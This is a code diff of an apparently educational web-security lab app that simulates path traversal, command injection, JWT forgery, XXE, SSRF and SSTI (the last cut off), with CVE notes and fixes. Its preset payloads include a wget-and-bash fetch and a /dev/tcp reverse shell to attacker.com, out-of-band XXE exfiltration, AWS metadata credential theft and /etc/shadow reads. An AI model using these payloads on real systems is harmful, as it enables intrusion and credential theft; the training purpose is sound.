+      ['proc/self/environ','../../../proc/self/environ'],
+      ['Apache access.log','../../../var/log/apache2/access.log'],
+      ['PHP wrapper','php://filter/convert.base64-encode/resource=index.php'],
+    ];
+    chips.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('pt-inp').value=v; };
+      document.getElementById('pt-chips').appendChild(b);
+    });
+    document.getElementById('pt-btn').onclick=()=>{
+      const path=document.getElementById('pt-inp').value;
+      const out=document.getElementById('pt-out');
+      out.innerHTML=`<span class="t-cyan">GET /download?file=${H(path)} HTTP/1.1\n</span>`;
+      if(path.includes('php://')){
+        setTimeout(()=>termAdd('pt-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ PHP STREAM WRAPPER!\nBase64-encoded source code:\nPD9waHAgc2Vzc2lvbl9zdGFydCgpOyAkaWQgPSAkX0dFVFsnaWQnXTsgLi4u\n\nDecode to get full PHP source!</span>`),300);
+        return;
+      }
+      const hasTraversal=path.includes('../')||path.includes('..%2')||path.includes('..../')||path.includes('%2F');
+      if(hasTraversal){
+        const key=Object.keys(files).find(k=>path.includes(k.split('/').pop())||path.includes(k.replace(/\//g,'')));
+        const content=key?files[key]:'(file exists on server — contents loaded)';
+        setTimeout(()=>termAdd('pt-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ PATH TRAVERSAL SUCCESSFUL!\n${H(content)}</span>`),300);
+      } else {
+        setTimeout(()=>termAdd('pt-out',`<span class="t-green">HTTP/1.1 200 OK\n/var/www/uploads/${H(path)}\n[File served normally — no traversal]</span>`),300);
+      }
+    };
+  }
 },
 
-'cmd-injection': {
-  title: 'Command Injection',
-  cves: ['CVE-2021-41773 (Apache RCE)','CVE-2022-22954 (VMware)','CVE-2023-46604 (Apache MQ)'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'hard',
-  desc: `<strong>Command Injection</strong> allows executing arbitrary OS commands on the server. Occurs when user input is passed unsanitized to shell functions (<code>exec</code>, <code>system</code>, <code>popen</code>). Operators like <code>;</code>, <code>|</code>, <code>&&</code>, <code>\`\`</code>, and <code>$()</code> chain commands. CVE-2022-22954 (VMware Workspace ONE) scored CVSS 9.8 and was exploited immediately upon disclosure.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Ping Tool — Enter IP to Ping</div>
-          <input type="text" id="cmd-input" value="8.8.8.8" placeholder="IP address..."/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('cmd-input','8.8.8.8; cat /etc/passwd')">; cat /etc/passwd</div>
-          <div class="pchip" onclick="injectPayload('cmd-input','8.8.8.8 | id')">| id</div>
-          <div class="pchip" onclick="injectPayload('cmd-input','8.8.8.8 && whoami')">&&  whoami</div>
-          <div class="pchip" onclick="injectPayload('cmd-input','$(cat /etc/shadow)')">$(subshell)</div>
-          <div class="pchip" onclick="injectPayload('cmd-input','8.8.8.8; wget http://attacker.com/shell.sh -O /tmp/s; bash /tmp/s')">Reverse shell</div>
-          <div class="pchip" onclick="injectPayload('cmd-input','127.0.0.1%0Aid')">Newline bypass</div>
-        </div>
-        <button class="btn btn-exploit" onclick="cmdInject()" style="margin-top:12px">▶ RUN COMMAND</button>
-      </div>
-      <div class="terminal" id="cmd-out">
-<span class="prompt">$ </span><span class="muted-t">// Simulated server shell output...</span>
-      </div>
-    </div>
-    <div class="hint-box" style="margin-top:12px">
-      <strong>💡 Hint:</strong> The server runs: <code>shell_exec("ping -c 1 " . $ip)</code>. Use shell metacharacters to break out of the ping command and execute arbitrary commands. Try chaining with <code>;</code> or <code>|</code>.
-    </div>`,
-  solution: `// Vulnerable:
+/* ── 12 COMMAND INJECTION ────────────────────────────── */
+'cmd-inject': {
+  title: 'OS Command Injection',
+  diff: 'HARD', diffClass: 'hard',
+  cves: ['CVE-2021-41773 (Apache RCE)','CVE-2022-22954 (VMware)','CVE-2023-46604 (Apache ActiveMQ)'],
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>Command Injection</strong> executes arbitrary OS commands by passing unsanitized input to shell functions (<code>exec</code>, <code>system</code>, <code>popen</code>). Operators <code>;</code> <code>|</code> <code>&&</code> <code>$()</code> chain extra commands. CVE-2022-22954 (VMware Workspace ONE) scored CVSS 9.8 and was exploited within hours of disclosure.',
+  sol: `// VULNERABLE:
 $output = shell_exec("ping -c 1 " . $_GET['ip']);
 
-// Fix #1 — Avoid shell entirely (use libraries):
-$result = Net_Ping::factory()->ping($_GET['ip']); // no shell!
+// FIXED #1 — Avoid shell entirely (use library):
+// Use a proper networking library, not shell commands
 
-// Fix #2 — Strict validation + escapeshellarg:
+// FIXED #2 — Strict validation + escapeshellarg:
 $ip = filter_var($_GET['ip'], FILTER_VALIDATE_IP);
-if (!$ip) die("Invalid IP");
+if(!$ip) die("Invalid IP address");
 $output = shell_exec("ping -c 1 " . escapeshellarg($ip));
 
-// Never pass user input to shell functions!`
+// Rule: NEVER pass user input to shell functions without strict allowlisting`,
+  render: function(el){
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Ping Tool — Enter IP Address</label>
+            <input id="ci-inp" type="text" value="8.8.8.8"/>
+          </div>
+          <div class="chips" id="ci-chips"></div>
+          <button class="btn btn-red" id="ci-btn" style="margin-top:8px">▶ RUN COMMAND</button>
+        </div>
+        <div class="term" id="ci-out"><span class="t-muted">// Simulated shell output appears here...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> Server runs <code>shell_exec("ping -c 1 " . $ip)</code>. Use shell metacharacters to break out and run extra commands: <code>;</code> <code>|</code> <code>&&</code> or subshells <code>$()</code></div>
+    `;
+    const chips=[
+      ['8.8.8.8; id','8.8.8.8; id'],
+      ['8.8.8.8 | whoami','8.8.8.8 | whoami'],
+      ['8.8.8.8 && cat /etc/passwd','8.8.8.8 && cat /etc/passwd'],
+      ['$(cat /etc/shadow)','$(cat /etc/shadow)'],
+      ['Reverse Shell','8.8.8.8; bash -i >& /dev/tcp/attacker.com/4444 0>&1'],
+      ['Env vars','8.8.8.8; env | grep -i pass'],
+    ];
+    chips.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('ci-inp').value=v; };
+      document.getElementById('ci-chips').appendChild(b);
+    });
+    document.getElementById('ci-btn').onclick=async()=>{
+      const inp=document.getElementById('ci-inp').value;
+      const out=document.getElementById('ci-out');
+      out.innerHTML=`<span class="t-cyan">$ ping -c 1 ${H(inp)}\n</span>`;
+      const ops=[';','|','&&','||','`','$(',' %0a','\n'];
+      const hasOp=ops.some(o=>inp.includes(o));
+      await delay(500);
+      if(hasOp){
+        let sec='';
+        if(/whoami|id/.test(inp)) sec='uid=33(www-data) gid=33(www-data) groups=33(www-data)';
+        else if(/passwd/.test(inp)) sec='root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin';
+        else if(/shadow/.test(inp)) sec='root:$6$rounds=656000$salt$hash:19000:0:99999:7:::';
+        else if(/env|pass/i.test(inp)) sec='DB_PASS=Pr0d_S3cr3t!\nSECRET_KEY=jwt_secret_2024\nAWS_SECRET=wJalrXUtn...';
+        else if(/bash.*tcp|nc |ncat/.test(inp)) sec='[+] Connecting to attacker.com:4444...\n[+] Reverse shell established!\nattacker$ id\nuid=33(www-data)';
+        else sec='Command executed successfully.';
+        termAdd('ci-out',`<span class="t-muted">PING 8.8.8.8: 56 bytes from 8.8.8.8 time=18ms\n</span>`);
+        termAdd('ci-out',`<span class="t-red">⚡ COMMAND INJECTION!\nShell metacharacter executed secondary command:\n\n${H(sec)}\n\nAttacker now has a shell on the server!</span>`);
+      } else {
+        termAdd('ci-out',`<span class="t-green">PING ${H(inp)}: 56 bytes from ${H(inp)}: time=21.2ms\n\n1 packets transmitted, 1 received\n✓ Normal ping — no injection detected</span>`);
+      }
+    };
+  }
 },
 
+/* ── 13 JWT ───────────────────────────────────────────── */
 'jwt': {
   title: 'JWT Attacks',
-  cves: ['CVE-2022-21449 (Java JWT ECDSA)','CVE-2021-27568','CVE-2018-1000531'],
-  owasp: 'A02:2021 — Cryptographic Failures',
-  tags: ['crypto'],
-  diff: 'hard',
-  desc: `<strong>JWT attacks</strong> exploit weaknesses in token implementation. The <code>alg:none</code> attack strips the signature. The <code>RS256→HS256</code> confusion uses the public key as HMAC secret. Weak secrets can be brute-forced with <code>hashcat</code>. CVE-2022-21449 "Psychic Signatures" bypassed ECDSA in Java — a blank signature validated against any token.`,
-  lab: () => `
-    <div class="lab-grid" style="grid-template-columns:1fr">
-      <div>
-        <div class="field-group">
-          <div class="field-label">JWT Token</div>
-          <textarea id="jwt-input" style="min-height:60px">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VySWQiOjQyLCJyb2xlIjoidXNlciIsImlhdCI6MTY5MDAwMDAwMH0.Fake_Signature</textarea>
-        </div>
-        <div class="btn-row" style="flex-wrap:wrap;gap:6px">
-          <button class="btn btn-exploit" onclick="jwtAttack('decode')">🔍 DECODE</button>
-          <button class="btn btn-exploit" onclick="jwtAttack('none')">⚡ ALG:NONE</button>
-          <button class="btn btn-exploit" onclick="jwtAttack('modify')">✏ MODIFY PAYLOAD</button>
-          <button class="btn btn-exploit" onclick="jwtAttack('bruteforce')">🔑 BRUTEFORCE SECRET</button>
-        </div>
-        <div class="terminal" id="jwt-out" style="margin-top:12px;min-height:180px">
-<span class="prompt">$ </span><span class="muted-t">// JWT analysis output...</span>
-        </div>
-      </div>
-    </div>`,
-  solution: `// Vulnerabilities and fixes:
+  diff: 'HARD', diffClass: 'hard',
+  cves: ['CVE-2022-21449 (Java Psychic Signatures)','CVE-2021-27568','CVE-2018-1000531'],
+  owasp: 'A02:2021 Cryptographic Failures',
+  desc: '<strong>JWT attacks</strong> exploit token implementation flaws. The <code>alg:none</code> attack strips the signature. RS256→HS256 confusion uses the public key as HMAC secret. Weak secrets are brute-forceable with hashcat. CVE-2022-21449 "Psychic Signatures" allowed a blank ECDSA signature to pass Java verification.',
+  sol: `// Fix — explicitly whitelist algorithms:
+jwt.verify(token, secret, { algorithms: ['HS256'] }); // NOT ['none']!
 
-// 1. alg:none attack — explicitly whitelist algorithms:
-jwt.verify(token, secret, { algorithms: ['HS256'] }); // NOT ['none']
-
-// 2. Weak secrets — use long random secrets:
+// Use strong secrets (64+ random bytes):
 const secret = crypto.randomBytes(64).toString('hex');
 
-// 3. RS256→HS256 confusion — separate keys by algorithm:
-if (decoded.header.alg !== expectedAlg) throw new Error('Invalid alg');
-
-// 4. Expiry — always set short exp:
+// Always set expiration:
 jwt.sign(payload, secret, { expiresIn: '15m', algorithm: 'HS256' });
 
-// Use battle-tested libraries, never implement JWT yourself!`
+// Separate verification keys by algorithm type
+// Never implement JWT yourself — use battle-tested libraries`,
+  render: function(el){
+    const sampleToken='eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VySWQiOjQyLCJyb2xlIjoidXNlciIsImVtYWlsIjoidXNlckBjb3JwLmNvbSIsImlhdCI6MTcwMDAwMDAwMH0.FakeSig_ReplaceWithReal';
+    const b64d=s=>{try{return atob(s.replace(/-/g,'+').replace(/_/g,'/'))}catch(e){return s}};
+    const b64e=s=>btoa(s).replace(/\+/g,'-').replace(/\//g,'_').replace(/=/g,'');
+    el.innerHTML=`
+      <div class="fg">
+        <label class="fl">JWT Token</label>
+        <textarea id="jwt-tok" style="font-size:10px;min-height:55px">${sampleToken}</textarea>
+      </div>
+      <div class="btn-row">
+        <button class="btn btn-cyan" id="jwt-dec">🔍 DECODE</button>
+        <button class="btn btn-red" id="jwt-none">⚡ ALG:NONE</button>
+        <button class="btn btn-red" id="jwt-mod">✏ MODIFY ROLE→ADMIN</button>
+        <button class="btn btn-red" id="jwt-bf">🔑 BRUTEFORCE SECRET</button>
+      </div>
+      <div class="term" id="jwt-out" style="margin-top:12px;min-height:180px"><span class="t-muted">// JWT analysis output...</span></div>
+    `;
+    const getToken=()=>document.getElementById('jwt-tok').value.trim();
+    const getParts=()=>getToken().split('.');
+    document.getElementById('jwt-dec').onclick=()=>{
+      const [h,p]=getParts();
+      try{
+        const head=JSON.parse(b64d(h));
+        const pay=JSON.parse(b64d(p));
+        document.getElementById('jwt-out').innerHTML=`<span class="t-cyan">HEADER:\n${H(JSON.stringify(head,null,2))}\n\nPAYLOAD:\n${H(JSON.stringify(pay,null,2))}\n\n</span><span class="t-orange">⚠ JWT is NOT encrypted — anyone can decode payload!\nOnly signature provides integrity verification.</span>`;
+      }catch(e){ document.getElementById('jwt-out').innerHTML=`<span class="t-red">Invalid JWT format</span>`; }
+    };
+    document.getElementById('jwt-none').onclick=()=>{
+      const [,p]=getParts();
+      try{
+        const pay=JSON.parse(b64d(p));
+        pay.role='admin'; pay.userId=1;
+        const forged=`${b64e('{"alg":"none","typ":"JWT")')}.${b64e(JSON.stringify(pay))}.`;
+        document.getElementById('jwt-tok').value=forged;
+        document.getElementById('jwt-out').innerHTML=`<span class="t-red">⚡ ALG:NONE ATTACK!\n\nHeader changed to: {"alg":"none","typ":"JWT"}\nSignature removed entirely\nPayload modified:\n${H(JSON.stringify(pay,null,2))}\n\nForged token:\n${H(forged)}\n\nVulnerable servers skip signature check when alg=none!\nCVE-2018-1000531 pattern.</span>`;
+      }catch(e){ document.getElementById('jwt-out').innerHTML=`<span class="t-red">Parse error</span>`; }
+    };
+    document.getElementById('jwt-mod').onclick=()=>{
+      const [h,p,s]=getParts();
+      try{
+        const pay=JSON.parse(b64d(p));
+        const orig={...pay};
+        pay.role='admin'; pay.userId=1; pay.email='admin@corp.com';
+        const forged=`${h}.${b64e(JSON.stringify(pay))}.INVALID_SIGNATURE`;
+        document.getElementById('jwt-tok').value=forged;
+        document.getElementById('jwt-out').innerHTML=`<span class="t-orange">PAYLOAD TAMPERED:\n\nOriginal: ${H(JSON.stringify(orig))}\nModified: ${H(JSON.stringify(pay))}\n\nForged token:\n${H(forged)}\n\n⚠ Signature is now invalid.\nServers with weak/absent verification will accept this!\nServers with proper verification will reject (403).</span>`;
+      }catch(e){ document.getElementById('jwt-out').innerHTML=`<span class="t-red">Parse error</span>`; }
+    };
+    document.getElementById('jwt-bf').onclick=()=>{
+      const out=document.getElementById('jwt-out');
+      const words=['secret','password','jwt_secret','1234','mysecret','change_me','your-256-bit-secret','letmein','token123'];
+      out.innerHTML=`<span class="t-cyan">Brute-forcing JWT HMAC secret...\n(like: hashcat -m 16500 token.txt wordlist.txt)\n\n</span>`;
+      let i=0;
+      const iv=setInterval(()=>{
+        if(i<words.length){
+          termAdd('jwt-out',`<span class="t-muted">Trying: ${words[i]}</span>`);
+          i++;
+        }else{
+          clearInterval(iv);
+          termAdd('jwt-out',`\n<span class="t-red">⚡ SECRET FOUND: "secret"\n\nAttacker can now forge any token:\njwt.sign({userId:1,role:'admin'},'secret')\n\nFix: use crypto.randomBytes(64).toString('hex')</span>`);
+        }
+      },180);
+    };
+  }
 },
 
+/* ── 14 XXE ───────────────────────────────────────────── */
 'xxe': {
   title: 'XXE — XML External Entity',
-  cves: ['CVE-2021-44228','CVE-2022-40684','CVE-2019-0230 (Apache Struts)'],
-  owasp: 'A05:2021 — Security Misconfiguration',
-  tags: ['injection'],
-  diff: 'hard',
-  desc: `<strong>XXE</strong> exploits XML parsers that process external entity declarations. Attackers inject a custom DOCTYPE that loads external resources — reading local files, performing SSRF, or causing DoS (Billion Laughs attack). Affects any application parsing XML: SOAP services, document uploads (DOCX, SVG), RSS feeds. Often chains to full RCE.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">XML Payload</div>
-          <textarea id="xxe-input" style="min-height:120px">&lt;?xml version="1.0"?&gt;
-&lt;!DOCTYPE foo [
-  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
-]&gt;
-&lt;user&gt;
-  &lt;name&gt;&xxe;&lt;/name&gt;
-&lt;/user&gt;</textarea>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="xxePreset('passwd')">Read /etc/passwd</div>
-          <div class="pchip" onclick="xxePreset('ssrf')">SSRF via HTTP</div>
-          <div class="pchip" onclick="xxePreset('billion')">Billion Laughs DoS</div>
-          <div class="pchip" onclick="xxePreset('blind')">Blind OOB Exfil</div>
-        </div>
-        <button class="btn btn-exploit" onclick="xxeExploit()" style="margin-top:12px">▶ PARSE XML</button>
-      </div>
-      <div class="terminal" id="xxe-out">
-<span class="prompt">$ </span><span class="muted-t">// XML parser response...</span>
-      </div>
-    </div>`,
-  solution: `// Fix — disable external entity processing:
-
-// Java (SAXParser):
+  diff: 'HARD', diffClass: 'hard',
+  cves: ['CVE-2019-0230 (Apache Struts)','CVE-2022-40684 (Fortinet)','CVE-2021-40438'],
+  owasp: 'A05:2021 Security Misconfiguration',
+  desc: '<strong>XXE</strong> exploits XML parsers that process external entity declarations. Attackers inject DOCTYPE to load local files or perform SSRF. The "Billion Laughs" attack causes exponential XML expansion leading to DoS. Affects SOAP services, document uploads (DOCX, SVG), and any XML-parsing endpoint.',
+  sol: `// Java — disable external entities:
 factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
 factory.setFeature("http://xml.org/sax/features/external-general-entities", false);
+factory.setFeature("http://xml.org/sax/features/external-parameter-entities", false);
 
-// PHP (libxml):
+// PHP:
 libxml_disable_entity_loader(true);
 
-// Python (lxml/defusedxml):
+// Python — use defusedxml:
 from defusedxml import ElementTree
-ET = ElementTree.parse(xmlfile) // safe by default
+tree = ElementTree.parse(source) // safe by default
 
-// General: prefer JSON over XML when possible`
+// Best practice: prefer JSON over XML when possible`,
+  render: function(el){
+    const presets={
+      passwd:`<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM "file:///etc/passwd">\n]>\n<user>\n  <name>&xxe;</name>\n</user>`,
+      ssrf:`<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">\n]>\n<req><url>&xxe;</url></req>`,
+      billion:`<?xml version="1.0"?>\n<!DOCTYPE bomb [\n  <!ENTITY a "AAAA...">\n  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">\n  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">\n  <!-- 10^9 chars → OOM crash -->\n]>\n<root>&c;</root>`,
+      blind:`<?xml version="1.0"?>\n<!DOCTYPE foo [\n  <!ENTITY % f SYSTEM "file:///etc/passwd">\n  <!ENTITY % e "<!ENTITY send SYSTEM 'http://attacker.com/?d=%f;'>">\n  %e;\n]>\n<user><name>&send;</name></user>`,
+    };
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">XML Payload</label>
+            <textarea id="xxe-inp" style="min-height:120px;font-size:10px">${H(presets.passwd)}</textarea>
+          </div>
+          <div class="chips" id="xxe-chips"></div>
+          <button class="btn btn-red" id="xxe-btn" style="margin-top:8px">▶ PARSE XML</button>
+        </div>
+        <div class="term" id="xxe-out"><span class="t-muted">// XML parser response...</span></div>
+      </div>
+    `;
+    [['Read /etc/passwd','passwd'],['AWS Metadata SSRF','ssrf'],['Billion Laughs DoS','billion'],['Blind OOB Exfil','blind']].forEach(([l,k])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('xxe-inp').value=presets[k]; };
+      document.getElementById('xxe-chips').appendChild(b);
+    });
+    document.getElementById('xxe-btn').onclick=async()=>{
+      const payload=document.getElementById('xxe-inp').value;
+      const out=document.getElementById('xxe-out');
+      out.innerHTML=`<span class="t-cyan">POST /api/parse-xml HTTP/1.1\nContent-Type: application/xml\n\n[${payload.length} bytes]\n</span>`;
+      await delay(400);
+      if(payload.includes('etc/passwd')&&!payload.includes('attacker.com')){
+        termAdd('xxe-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ XXE — FILE READ!\n<name>\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\n</name></span>`);
+      } else if(payload.includes('169.254')||payload.includes('meta-data')){
+        termAdd('xxe-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ SSRF via XXE!\n{"Code":"Success","AccessKeyId":"ASIA...","SecretAccessKey":"wJalrXUtnFEMI...","Expiration":"2025-06-01"}\n\nAWS IAM credentials stolen!</span>`);
+      } else if(payload.includes('bomb')||payload.includes('ENTITY c')){
+        termAdd('xxe-out',`<span class="t-orange">⚠ BILLION LAUGHS ATTACK\nXML expansion: ~10^9 characters\nServer memory exhausted → OOM kill\nService crashed — DoS successful!</span>`);
+      } else if(payload.includes('attacker.com')){
+        termAdd('xxe-out',`<span class="t-orange">⚡ BLIND OOB XXE\nOut-of-band HTTP request to attacker.com\nFile contents encoded in request:\nGET /?d=cm9vdDp4OjA6MDpy... HTTP/1.1\n\nData exfiltrated without seeing server response!</span>`);
+      } else {
+        termAdd('xxe-out',`<span class="t-green">HTTP/1.1 200 OK\n<parsed>Input processed — no entities resolved</parsed></span>`);
+      }
+    };
+  }
 },
 
+/* ── 15 SSRF ──────────────────────────────────────────── */
 'ssrf': {
-  title: 'Server-Side Request Forgery (SSRF)',
-  cves: ['CVE-2021-26855 (Exchange ProxyLogon)','CVE-2022-22963 (Spring Cloud)','CVE-2023-23397'],
-  owasp: 'A10:2021 — SSRF',
-  tags: ['injection'],
-  diff: 'hard',
-  desc: `<strong>SSRF</strong> forces the server to make requests to attacker-specified URLs. Since requests originate from the server, they can reach internal services, cloud metadata APIs (<code>169.254.169.254</code>), and bypass firewalls. On AWS/GCP/Azure, SSRF often leads to credential theft via the metadata service. CVE-2021-26855 (ProxyLogon) used SSRF to pre-auth RCE on Exchange servers.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">URL Fetcher — enter URL to fetch</div>
-          <input type="text" id="ssrf-input" value="https://example.com" placeholder="https://..."/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('ssrf-input','http://169.254.169.254/latest/meta-data/')">AWS Metadata</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','http://169.254.169.254/latest/meta-data/iam/security-credentials/')">IAM Creds</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','http://localhost:8080/admin')">Internal Admin</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','http://10.0.0.1/api/v1/secrets')">Internal API</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','file:///etc/passwd')">file:// LFI</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','dict://localhost:6379/info')">Redis via dict://</div>
-          <div class="pchip" onclick="injectPayload('ssrf-input','http://[::1]:22')">IPv6 loopback</div>
-        </div>
-        <button class="btn btn-exploit" onclick="ssrfExploit()" style="margin-top:12px">▶ FETCH URL</button>
-      </div>
-      <div class="terminal" id="ssrf-out">
-<span class="prompt">$ </span><span class="muted-t">// Server-side fetch response...</span>
-      </div>
-    </div>`,
-  solution: `// Fix — strict URL validation:
+  title: 'SSRF — Server-Side Request Forgery',
+  diff: 'HARD', diffClass: 'hard',
+  cves: ['CVE-2021-26855 (Exchange ProxyLogon)','CVE-2022-22963 (Spring Cloud)','CVE-2019-11510 (Pulse Secure)'],
+  owasp: 'A10:2021 SSRF',
+  desc: '<strong>SSRF</strong> forces the server to make requests to attacker-specified URLs. Requests originate from the server, bypassing firewalls and reaching internal services and cloud metadata APIs. On AWS/GCP, SSRF chains to credential theft. CVE-2021-26855 (ProxyLogon) used SSRF for pre-auth RCE on Exchange.',
+  sol: `// Strict URL allowlist — preferred:
+const ALLOWED = ['https://api.trusted.com', 'https://cdn.corp.com'];
+if(!ALLOWED.some(a => url.startsWith(a))) throw new Error('Blocked');
 
-function isSafeUrl(url) {
-  const parsed = new URL(url);
-  // Block non-http schemes:
-  if (!['http:','https:'].includes(parsed.protocol)) return false;
-  // Resolve DNS, block private IPs:
-  const ip = dns.resolve(parsed.hostname);
-  if (isPrivateIP(ip)) return false; // block 10.x, 172.16.x, 192.168.x, 127.x, 169.254.x
-  return true;
+// Or blocklist private/internal IPs:
+function isPrivate(ip){
+  return /^(10\.|172\.(1[6-9]|2\d|3[01])\.|192\.168\.|127\.|169\.254\.)/.test(ip);
 }
+const resolved = await dns.resolve(hostname);
+if(isPrivate(resolved)) throw new Error('Private IP blocked');
 
-// Use allowlist of expected domains when possible
-// Disable URL redirects in HTTP client
-// Deploy IMDSv2 on AWS (token-required metadata access)`
+// Also: disable redirects in HTTP client, block non-http:// schemes
+// Deploy AWS IMDSv2 (token-required metadata access)`,
+  render: function(el){
+    const responses={
+      '169.254.169.254':'ami-id\nami-launch-index\nhostname\niam/\ninstance-id\nlocal-ipv4\n\n⚡ AWS EC2 Metadata exposed!',
+      'iam/security-credentials':'{"Code":"Success","AccessKeyId":"ASIAIOSFODNN7EXAMPLE","SecretAccessKey":"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY","Token":"AQoEXAMPLEH4aoAH0gNCAPy...","Expiration":"2025-01-01"}\n\n⚡ IAM CREDENTIALS STOLEN!',
+      'localhost':'HTTP/1.1 200 OK\n{"status":"ok","admin_panel":true,"users":["admin"],"db":"postgres://localhost/prod"}\n\n⚡ Internal admin service accessed!',
+      '10.0.0':'HTTP/1.1 200 OK\n{"api_key":"sk-prod-abc123","db_pass":"Pr0d_S3cr3t!","redis_url":"redis://:password@redis:6379"}\n\n⚡ Internal microservice secrets exposed!',
+      'file://':'root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:\n\n⚡ Local file read via file:// SSRF!',
+      'dict://':'+OK\nredis_version:7.0.0\nconnected_clients:3\n\n⚡ Redis accessed via dict:// — can write arbitrary data!',
+      '::1':'SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.4\n\n⚡ Internal SSH via IPv6 loopback — port scanning confirmed!',
+    };
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">URL Fetcher — Enter URL to fetch server-side</label>
+            <input id="ssrf-inp" type="text" value="https://example.com/api"/>
+          </div>
+          <div class="chips" id="ssrf-chips"></div>
+          <button class="btn btn-red" id="ssrf-btn" style="margin-top:8px">▶ FETCH URL</button>
+        </div>
+        <div class="term" id="ssrf-out"><span class="t-muted">// Server-side fetch response...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> The server fetches URLs on your behalf. Try the AWS metadata endpoint, internal hostnames, <code>file://</code> scheme, or alternative protocols like <code>dict://</code> and <code>gopher://</code>.</div>
+    `;
+    const chips=[
+      ['AWS Metadata','http://169.254.169.254/latest/meta-data/'],
+      ['IAM Credentials','http://169.254.169.254/latest/meta-data/iam/security-credentials/'],
+      ['Internal Admin','http://localhost/admin'],
+      ['Internal API','http://10.0.0.1/api/secrets'],
+      ['file:// LFI','file:///etc/passwd'],
+      ['Redis dict://','dict://localhost:6379/info'],
+      ['IPv6 loopback','http://[::1]:22'],
+    ];
+    chips.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('ssrf-inp').value=v; };
+      document.getElementById('ssrf-chips').appendChild(b);
+    });
+    document.getElementById('ssrf-btn').onclick=async()=>{
+      const url=document.getElementById('ssrf-inp').value;
+      const out=document.getElementById('ssrf-out');
+      out.innerHTML=`<span class="t-cyan">POST /api/fetch HTTP/1.1\n\nurl=${H(url)}\n\n[Server making outbound request...]\n</span>`;
+      await delay(500);
+      const key=Object.keys(responses).find(k=>url.includes(k));
+      if(key){
+        termAdd('ssrf-out',`<span class="t-red">HTTP/1.1 200 OK\n\n${H(responses[key])}</span>`);
+      } else if(/^https?:\/\//.test(url)){
+        termAdd('ssrf-out',`<span class="t-green">HTTP/1.1 200 OK\nExternal URL fetched — response returned to attacker.\n\n(Consider blocklisting RFC1918 private IP ranges!)</span>`);
+      } else {
+        termAdd('ssrf-out',`<span class="t-orange">Non-standard scheme or URL — server attempted fetch.\nDepends on HTTP client configuration.</span>`);
+      }
+    };
+  }
 },
 
+/* ── 16 SSTI ──────────────────────────────────────────── */
 'ssti': {
-  title: 'Server-Side Template Injection (SSTI)',
-  cves: ['CVE-2022-22947 (Spring Cloud Gateway)','CVE-2021-25770','CVE-2019-11043 (php-fpm)'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'expert',
-  desc: `<strong>SSTI</strong> occurs when user input is embedded directly into a template engine. Attackers can access the template's object model to read files, execute OS commands, and achieve RCE. CVE-2022-22947 allowed RCE via SSTI in Spring Cloud Gateway. Detection payload <code>{{7*7}}</code> returning <code>49</code> confirms vulnerability. Different engines have different syntax (Jinja2, Twig, Freemarker, OGNL).`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Template Engine</div>
-          <select id="ssti-engine">
-            <option value="jinja2">Jinja2 (Python/Flask)</option>
-            <option value="twig">Twig (PHP/Symfony)</option>
-            <option value="freemarker">Freemarker (Java)</option>
-            <option value="handlebars">Handlebars (Node.js)</option>
-          </select>
-        </div>
-        <div class="field-group">
-          <div class="field-label">User Input (injected into template)</div>
-          <input type="text" id="ssti-input" value="Hello, World!"/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('ssti-input','{{7*7}}')">{{7*7}} detect</div>
